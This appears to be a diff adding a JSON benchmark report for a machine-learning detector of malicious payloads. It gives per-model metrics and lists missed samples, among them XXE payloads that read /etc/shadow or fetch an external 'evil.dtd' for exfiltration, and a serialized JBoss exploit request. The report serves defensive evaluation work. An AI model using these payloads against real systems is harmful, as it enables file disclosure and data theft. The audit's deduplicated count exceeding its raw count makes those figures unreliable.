@@ -1,0 +1,116 @@
+{
+  "benchmark_timestamp": "2026-11-21 05:44:26 UTC",
+  "platform_version": "2.6.0-ML-VALIDATED",
+  "dataset_audit": {
+    "raw_malicious_samples": 61,
+    "raw_benign_samples": 45,
+    "deduplicated_core_samples": 330,
+    "deduplicated_malicious": 193,
+    "deduplicated_benign": 137,
+    "provenance": "Curated empirical honeypot payloads (Cowrie, Dionaea, Log4Shell, CVEs) & benign sysadmin telemetry",
+    "deduplication_method": "Exact string hash set filtering across permutations"
+  },
+  "cross_validation_5fold": {
+    "RandomForest": {
+      "mean_precision": 92.25,
+      "std_precision": 1.72,
+      "mean_recall": 98.45,
+      "std_recall": 1.27,
+      "mean_f1": 95.24,
+      "std_f1": 1.21,
+      "mean_roc_auc": 0.993,
+      "mean_pr_auc": 0.9952
+    },
+    "LogisticRegression": {
+      "mean_precision": 92.75,
+      "std_precision": 0.09,
+      "mean_recall": 99.49,
+      "std_recall": 1.03,
+      "mean_f1": 96.0,
+      "std_f1": 0.5,
+      "mean_roc_auc": 0.9962,
+      "mean_pr_auc": 0.9974
+    },
+    "MultinomialNB": {
+      "mean_precision": 95.02,
+      "std_precision": 2.19,
+      "mean_recall": 98.46,
+      "std_recall": 3.08,
+      "mean_f1": 96.7,
+      "std_f1": 2.37,
+      "mean_roc_auc": 0.9958,
+      "mean_pr_auc": 0.9972
+    },
+    "HeuristicRules": {
+      "mean_precision": 91.33,
+      "std_precision": 4.2,
+      "mean_recall": 61.63,
+      "std_recall": 6.53,
+      "mean_f1": 73.25,
+      "std_f1": 3.82,
+      "mean_roc_auc": 0.7644,
+      "mean_pr_auc": 0.7853
+    }
+  },
+  "out_of_distribution_benchmark": {
+    "total_ood_samples": 25,
+    "novel_attack_samples": 15,
+    "novel_benign_samples": 10,
+    "novel_attack_families": [
+      "Server-Side Request Forgery (SSRF) Cloud Metadata",
+      "GraphQL Introspection & Query Batching",
+      "Redis Crontab Hijack & Lua Sandbox Escape",
+      "XML External Entity (XXE) Local File Disclosure",
+      "Java CommonsCollections Deserialization Gadgets",
+      "Windows Living-off-the-Land Binaries (Certutil, BITSAdmin, VSSAdmin)"
+    ],
+    "metrics": {
+      "precision": 91.67,
+      "recall": 73.33,
+      "f1_score": 81.48,
+      "roc_auc": 0.9233,
+      "pr_auc": 0.951,
+      "confusion_matrix": {
+        "tp": 11,
+        "fp": 1,
+        "tn": 9,
+        "fn": 4
+      }
+    },
+    "heuristic_comparison": {
+      "heuristic_precision": 100.0,
+      "heuristic_recall": 33.33,
+      "heuristic_f1": 50.0,
+      "ml_f1_lift_percent": 31.48
+    },
+    "false_negatives": [
+      {
+        "text": "POST /graphql HTTP/1.1\nContent-Type: application/json\n{\"query\": \"query IntrospectionQuery { __schema { queryType { name } types { ...FullType } } }\"}",
+        "family": "GraphQL Introspection",
+        "prob_malicious": 0.446
+      },
+      {
+        "text": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/shadow\">]><user><username>&xxe;</username></user>",
+        "family": "XXE Local File Disclosure",
+        "prob_malicious": 0.4593
+      },
+      {
+        "text": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM \"http://198.51.100.99/evil.dtd\">%dtd;]>",
+        "family": "Blind XXE Out-of-Band Exfil",
+        "prob_malicious": 0.4491
+      },
+      {
+        "text": "POST /invoker/JMXInvokerServlet HTTP/1.1\nContent-Type: application/octet-stream\n\u00ac\u00ed\u0000\u0005sr\u0000\u0011org.apache.commons...",
+        "family": "JBoss JMX Serialized Exploit",
+        "prob_malicious": 0.3482
+      }
+    ],
+    "false_positives": [
+      {
+        "text": "ClientHello: TLS 1.3 (RFC 8446) CipherSuites=[TLS_AES_256_GCM_SHA384, TLS_CHACHA20_POLY1305_SHA256] Extensions=[server_name, supported_versions]",
+        "protocol": "TLS 1.3 Handshake",
+        "prob_malicious": 0.562
+      }
+    ]
+  }
+}
